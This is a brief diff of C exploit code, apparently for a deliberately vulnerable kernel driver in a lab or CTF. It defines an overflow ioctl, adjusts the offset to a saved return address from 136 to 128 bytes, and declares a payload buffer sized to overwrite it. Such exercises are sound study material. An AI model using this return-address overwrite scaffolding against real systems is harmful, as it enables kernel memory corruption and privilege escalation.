@@ -6,7 +6,7 @@
 struct v_req {unsigned long len; void *buf;};
 #define VULN_OVERFLOW _IOW('V', 1, struct v_req)
 
-#define OFFSET 136 /*bytes from buffer to start return addr*/
+#define OFFSET 128 /*bytes from buffer to start return addr*/
 
 int main(void){
     unsigned char paylaod[OFFSET + 8];
